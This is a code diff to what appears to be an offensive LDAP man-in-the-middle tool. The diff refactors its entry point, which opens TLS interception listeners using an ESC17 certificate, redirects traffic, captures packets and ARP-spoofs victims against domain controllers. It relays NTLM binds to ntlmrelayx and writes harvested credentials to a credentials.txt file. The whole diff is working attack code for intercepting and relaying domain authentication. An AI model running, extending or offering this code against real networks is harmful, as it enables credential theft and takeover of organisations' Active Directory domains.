@@ -24,8 +24,8 @@ import time
 
 from ..certs import CertStore, upstream_context
 from ..logging_utils import cred, log
-from ..net import (ARPSpoofer, NetRedirect, Shutdown,
-                   exclude_targets, expand_targets, is_ipv6, listen_socket, original_dst)
+from ..net import (ARPSpoofer, Shutdown, enable_redirects, start_capture, exclude_targets, expand_targets,
+                   is_ipv6, open_listeners, original_dst, start_accept_loops)
 
 STARTTLS_OID = b"1.3.6.1.4.1.1466.20037"
 
@@ -1679,7 +1679,7 @@ class LdapConn(threading.Thread):
 # Entry point
 # --------------------------------------------------------------------------- #
 def run(args):
-    targets = exclude_targets(expand_targets(args.targets), args.exclude)
+    targets = exclude_targets(expand_targets(args.targets or ""), args.exclude)
     ports = [int(p) for p in args.ports.split(",")]
     log.info("[*] LDAPS mode  ports=%s  strip=%s  %d target(s)",
              ports, args.strip, len(targets))
@@ -1723,29 +1723,18 @@ def run(args):
         log.info("[RELAY] NTLM binds relayed to ntlmrelayx ldaprelayserver %s "
                  "(PR #2026)", LdapConn.relay_to)
 
-    srv = listen_socket(args.listen_addr, args.proxy_port)
-    log.info("[TLS] LDAP MITM listening on [%s]:%d (ESC17 cert)", args.listen_addr, args.proxy_port)
+    socks = open_listeners(args, args.proxy_port, "TLS LDAP MITM (ESC17 cert)")
 
     only_set = {i.strip() for i in (args.only_ips or "").split(",") if i.strip()}
     only_set |= set(dc_map)                         # the --dc IPs are intercepted
     only_ips = sorted(only_set) or None
     if only_ips:
         log.info("[NET] targeted DCs: %s", ", ".join(only_ips))
-    redirect = NetRedirect(ports, args.proxy_port, only_ips, ipv6=is_ipv6(args.listen_addr))
     shutdown = Shutdown()
     spoofer = None
-
-    def accept_loop():
-        while not shutdown.stopping():
-            try:
-                LdapConn(srv.accept()[0]).start()
-            except OSError:
-                break
-
-    redirect.enable()
-    shutdown.register(lambda: srv.close())
-    shutdown.register(redirect.disable)
-    if not args.no_arp:
+    enable_redirects(args, shutdown, ports, args.proxy_port, only_ips)
+    start_capture(args, shutdown, ports)
+    if not (args.no_arp or args.no_spoofing):
         # also poison the victims AGAINST the DCs (intra-/24 LDAP traffic = direct L2,
         # does not go through the gateway) - see the RDP mode.
         spoofer = ARPSpoofer(targets, args.gateway, args.interface,
@@ -1753,7 +1742,7 @@ def run(args):
         spoofer.start()
         shutdown.register(spoofer.stop)
 
-    threading.Thread(target=accept_loop, daemon=True).start()
+    start_accept_loops(socks, shutdown, LdapConn)
     log.info("[*] Waiting for LDAP binds... (Ctrl-C to stop)")
     log.info("[*] Credentials -> %s/credentials.txt", args.logdir)
     shutdown.serve_forever()
